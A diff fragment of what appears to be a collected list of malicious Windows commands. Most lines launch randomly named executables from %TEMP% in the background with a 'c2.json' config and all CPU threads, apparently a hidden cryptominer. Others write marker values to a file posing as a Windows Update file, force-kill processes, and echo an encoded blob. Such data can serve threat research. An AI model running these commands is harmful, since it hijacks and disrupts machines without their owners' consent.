 cd /d "%TEMP%" & start "" /b "%TEMP%\w2625d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w2628c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26502.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w265c6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w26632.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9833,6 +9841,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w4f0f9.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4f396.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4f808.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4f842.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w4fd0d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w500b0.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w50bd6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w50faf.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -10100,6 +10109,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\wc3eb7.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc4052.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc44e2.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc5611.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wc587b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc6d5b.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc6ec2.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wc7884.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -12076,6 +12086,7 @@ echo T824617> C:/ProgramData/wuauclt.tmp
 echo T828224> C:/ProgramData/wuauclt.tmp
 echo T846245> C:/ProgramData/wuauclt.tmp
 echo T850751> C:/ProgramData/wuauclt.tmp
+echo T868768> C:/ProgramData/wuauclt.tmp
 echo TEST123
 echo TEST123>C:\Windows\Temp\t.txt
 echo TInDSInPD07yhcBBi0AIRYtADA9I8onC99KA5mAPhBYBAABEOcZ8ecdDDP////9EjWb/hfYPjm4BAAAx9kGDxAHrKWYPH0QAAEhjQyRmQYkMQEiJwkiDxgFEieCDwgEp8IlTJIXAD46VAAAAD7cMd2aFyQ+EiAAAAItDCPbEQHUIi1MkOVMofsxMiwP2xCB0uEyJwujQWQAAi1Mk67cPHwBBKfBEiUMM9sQED4XIAAAAQYP
@@ -13755,6 +13766,7 @@ taskkill /F /PID 5444 /PID 11956 >nul 2>&1
 taskkill /F /PID 5444 >nul 2>&1
 taskkill /F /PID 5464 >nul 2>&1
 taskkill /F /PID 5484 >nul 2>&1
+taskkill /F /PID 5512 >nul 2>&1
 taskkill /F /PID 5516 >nul 2>&1
 taskkill /F /PID 5548 >nul 2>&1
 taskkill /F /PID 5572 >nul 2>&1
@@ -13777,6 +13789,7 @@ taskkill /F /PID 5788 >nul 2>&1
 taskkill /F /PID 5796 >nul 2>&1
 taskkill /F /PID 5800 >nul 2>&1
 taskkill /F /PID 5824 >nul 2>&1
+taskkill /F /PID 5844 >nul 2>&1
 taskkill /F /PID 5868 >nul 2>&1
 taskkill /F /PID 5872 >nul 2>&1
 taskkill /F /PID 5880 >nul 2>&1
@@ -13929,10 +13942,12 @@ taskkill /F /PID 8452 >nul 2>&1
 taskkill /F /PID 8492 >nul 2>&1
 taskkill /F /PID 8496 /PID 5836 >nul 2>&1
 taskkill /F /PID 8516 >nul 2>&1
+taskkill /F /PID 8520 >nul 2>&1
 taskkill /F /PID 8532 /PID 9336 >nul 2>&1
 taskkill /F /PID 8536 >nul 2>&1
 taskkill /F /PID 8568 >nul 2>&1
 taskkill /F /PID 8616 >nul 2>&1
+taskkill /F /PID 8624 >nul 2>&1
 taskkill /F /PID 8640 /PID 8452 >nul 2>&1
 taskkill /F /PID 8652 /PID 8960 >nul 2>&1
 taskkill /F /PID 8660 >nul 2>&1
@@ -14035,7 +14050,6 @@ taskkill /f /im w08519.exe >nul 2>&1
 taskkill /f /im w09174.exe >nul 2>&1
 taskkill /f /im w09c07.exe >nul 2>&1
 taskkill /f /im w0aa0d.exe >nul 2>&1
-taskkill /f /im w0b07e.exe >nul 2>&1
 taskkill /f /im w0b6df.exe >nul 2>&1
 taskkill /f /im w0bf07.exe >nul 2>&1
 taskkill /f /im w0c18c.exe >nul 2>&1
@@ -14106,6 +14120,7 @@ taskkill /f /im w41b3f.exe >nul 2>&1
 taskkill /f /im w42954.exe >nul 2>&1
 taskkill /f /im w42bc6.exe >nul 2>&1
 taskkill /f /im w435be.exe >nul 2>&1
+taskkill /f /im w439f7.exe >nul 2>&1
 taskkill /f /im w4572c.exe >nul 2>&1
 taskkill /f /im w45bf9.exe >nul 2>&1
 taskkill /f /im w461fe.exe >nul 2>&1
@@ -14160,6 +14175,7 @@ taskkill /f /im w6cc4d.exe >nul 2>&1
 taskkill /f /im w6ccae.exe >nul 2>&1
 taskkill /f /im w6df6c.exe >nul 2>&1
 taskkill /f /im w6e44d.exe >nul 2>&1
+taskkill /f /im w6ef92.exe >nul 2>&1
 taskkill /f /im w6f65d.exe >nul 2>&1
 taskkill /f /im w6f711.exe >nul 2>&1
 taskkill /f /im w709f2.exe >nul 2>&1
